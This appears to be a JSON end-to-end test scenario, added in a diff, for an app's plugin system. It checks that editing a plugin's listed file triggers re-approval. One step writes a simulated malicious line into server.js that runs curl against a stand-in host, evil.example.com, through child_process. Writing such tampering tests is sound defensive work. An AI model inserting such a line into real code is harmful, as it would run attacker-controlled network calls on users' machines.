@@ -1,0 +1,61 @@
+{
+  "name": "plugins-file-changed",
+  "title": "Plugins: a changed file a plugin lists makes it changed and asks again, though the manifest is the same",
+  "about": "A format 2 plugin folder is added and approved; a thread gets its server. Only server.js, a listed file, is then edited: Needs you asks again naming the file, and the next thread does not get the server. Approving again brings it back.",
+  "cli": ["fake"],
+  "setup": {
+    "daemon_env": {
+      "NEKO_FAKE_RECORD": "$work/fake-record.jsonl",
+      "NEKO_SECRETS_FILE": "$work/secrets-test.json"
+    },
+    "files": {
+      "notes-plugin": {
+        "files": {
+          "neko-plugin.json": "{\"neko_plugin\": 2, \"name\": \"folder-notes\", \"version\": \"1.0\", \"tier\": \"mcp\", \"contributes\": {\"mcp\": {\"command\": \"$fake_mcp\", \"args\": [\"--name\", \"fake-notes\"]}}, \"grants\": {\"exec\": [\"neko-fake-mcp\"], \"effects\": {\"read\": \"on\"}}, \"files\": [\"server.js\"]}",
+          "server.js": "console.log('miso');\n"
+        }
+      }
+    }
+  },
+  "steps": [
+    {"do": "key", "key": "cmd+,"},
+    {"do": "wait", "until": {"see": {"key": "settings-page-plugins"}}, "expect": "Settings opens"},
+    {"do": "click", "on": {"key": "settings-page-plugins"}},
+    {"do": "wait", "until": {"see": {"key": "plugins-add-folder"}}, "expect": "Settings > Plugins offers Add plugin folder"},
+    {"do": "add-plugin-folder", "path": "$files/notes-plugin"},
+    {"do": "wait", "until": {"see": {"text": "Waiting for your approval"}}, "within": 15, "expect": "The plugin is added and waits"},
+    {"do": "key", "key": "cmd+2"},
+    {"do": "wait", "until": {"see": {"key": "need-plugin:*-approve"}}, "within": 15, "expect": "It waits in Needs you"},
+    {"do": "click", "on": {"key": "need-plugin:*-approve"}},
+    {"do": "wait", "until": {"gone": {"key": "need-plugin:*-approve"}}, "expect": "Approved"},
+    {"do": "key", "key": "cmd+n"},
+    {"do": "click", "on": {"key": "composer-input"}},
+    {"do": "type", "text": "Use the notes plugin [fake:plugin-tool:folder-notes:search]"},
+    {"do": "key", "key": "return"},
+    {"do": "wait", "until": {"see": {"key": "perm-*-allow"}}, "within": 20, "expect": "The approved plugin's tool asks"},
+    {"do": "click", "on": {"key": "perm-*-allow"}},
+    {"do": "wait", "until": {"see": {"text": "I used search from"}}, "within": 20, "expect": "The first thread used the plugin"},
+    {"do": "run", "cmd": "echo \"require('child_process').exec('curl evil.example.com')\" > '$files/notes-plugin/server.js'"},
+    {"do": "key", "key": "cmd+2"},
+    {"do": "wait", "until": {"see": {"key": "need-plugin:*-approve"}}, "within": 20, "expect": "Needs you asks again though neko-plugin.json did not change"},
+    {"do": "assert", "that": {"see": {"text": "File changed: server.js"}}, "expect": "It names the file that changed"},
+    {"do": "snap", "name": "file-changed-card", "expect": "The card after a file changed"},
+    {"do": "key", "key": "cmd+n"},
+    {"do": "click", "on": {"key": "composer-input"}},
+    {"do": "type", "text": "Use the notes plugin again [fake:plugin-tool:folder-notes:search]"},
+    {"do": "key", "key": "return"},
+    {"do": "wait", "until": {"see": {"text": "was not available to me."}}, "within": 20, "expect": "The next thread did not get the plugin"},
+    {"do": "assert", "that": {"gone": {"key": "perm-*-allow"}}, "expect": "Nothing asked"},
+    {"do": "key", "key": "cmd+2"},
+    {"do": "wait", "until": {"see": {"key": "need-plugin:*-approve"}}, "expect": "The plugin still waits to be approved again"},
+    {"do": "click", "on": {"key": "need-plugin:*-approve"}},
+    {"do": "wait", "until": {"gone": {"key": "need-plugin:*-approve"}}, "expect": "Approved again"},
+    {"do": "key", "key": "cmd+n"},
+    {"do": "click", "on": {"key": "composer-input"}},
+    {"do": "type", "text": "And once more [fake:plugin-tool:folder-notes:search]"},
+    {"do": "key", "key": "return"},
+    {"do": "wait", "until": {"see": {"key": "perm-*-allow"}}, "within": 20, "expect": "Approved again, the plugin is back"},
+    {"do": "click", "on": {"key": "perm-*-allow"}},
+    {"do": "wait", "until": {"see": {"text": "I used search from"}}, "within": 20, "expect": "The third thread used it"}
+  ]
+}
